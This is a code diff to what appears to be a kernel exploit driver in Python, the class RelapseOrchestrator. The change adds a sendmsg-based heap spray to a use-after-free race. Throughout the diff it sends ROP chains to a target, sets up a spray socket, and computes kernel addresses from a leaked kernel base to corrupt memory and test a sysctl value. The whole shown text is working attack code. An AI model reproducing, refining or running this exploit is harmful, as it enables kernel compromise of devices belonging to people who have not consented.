@@ -115,6 +115,9 @@ class RelapseOrchestrator(RelapseStageMixin):
         min_waiters = required + 2
         if self.tune['waiters'] < min_waiters:
             self.tune['waiters'] = min_waiters
+        if required > 1 and self.tune['spray_mode'] == 'aio':
+            self.tune['spray_mode'] = 'sendmsg'
+        self.spray_fd = None
 
         buf_off = rop.N_BUF_RECV
         self.BUF = N + buf_off
@@ -373,6 +376,16 @@ class RelapseOrchestrator(RelapseStageMixin):
         group_ids = bytearray(group_count * 4)
         for i in range(group_count):
             struct.pack_into('<I', group_ids, i * 4, all_ids[i])
+
+        # ── Setup sendmsg spray socket (if needed) ──
+        if self.tune['spray_mode'] == 'sendmsg':
+            chain = self.stage_setup_spray_socket()
+            self._send_chain(chain)
+            spray_pair = _recv_exact(conn, 8)
+            self.spray_fd = _u32(spray_pair, 0)
+            aio_fds.extend([_u32(spray_pair, 0), _u32(spray_pair, 4)])
+            print(f'  Spray socket: fd={self.spray_fd}')
+            _phase('spray_socket')
 
         # ── Arm OID A ──
         success = self._arm_oid(
@@ -950,6 +963,11 @@ class RelapseOrchestrator(RelapseStageMixin):
                 f'have at most {group_count - 2} (increase waiters to {required_decrements + 2}+)'
             )
 
+        use_sendmsg = (self.tune['spray_mode'] == 'sendmsg' and
+                       self.spray_fd is not None)
+        if use_sendmsg:
+            print(f'  [{tag}] using sendmsg spray (fd={self.spray_fd})')
+
         max_attempts = 15 if required_decrements > 1 else 5
         for attempt in range(max_attempts):
             print(f'  [{tag}] attempt {attempt+1}/{max_attempts}')
@@ -972,7 +990,8 @@ class RelapseOrchestrator(RelapseStageMixin):
             self._send_chain(chain)
             _recv_exact(self.conn, 4)
 
-            chain = self.stage_race_fire(group_count, uaf_only=False)
+            chain = self.stage_race_fire(group_count,
+                                         uaf_only=use_sendmsg)
             self._send_chain(chain)
             rv_data = _recv_exact(self.conn, 8)
             wait_rv = struct.unpack_from('<i', rv_data, 0)[0]
@@ -989,12 +1008,21 @@ class RelapseOrchestrator(RelapseStageMixin):
             if first_pending < 0:
                 continue
 
+            mutex_kaddr = self.kbase + self.ro['node_mutex']
+            num_reqs = self.tune['requests']
             heads = group_count - 1
             for ci in range(heads):
                 if ci == first_pending:
                     continue
-                chain = self.stage_cancel_and_test(
-                    group_ids, ci, sysctl_name, TEST_VAL)
+                if use_sendmsg:
+                    target_kaddr = self.kbase + target2_rva
+                    chain = self.stage_cancel_spray_and_test(
+                        group_ids, ci, self.spray_fd,
+                        target_kaddr, mutex_kaddr,
+                        sysctl_name, num_reqs, TEST_VAL)
+                else:
+                    chain = self.stage_cancel_and_test(
+                        group_ids, ci, sysctl_name, TEST_VAL)
                 self._send_chain(chain)
                 data = _recv_exact(self.conn, 12)
                 orig = _u32(data, 0)
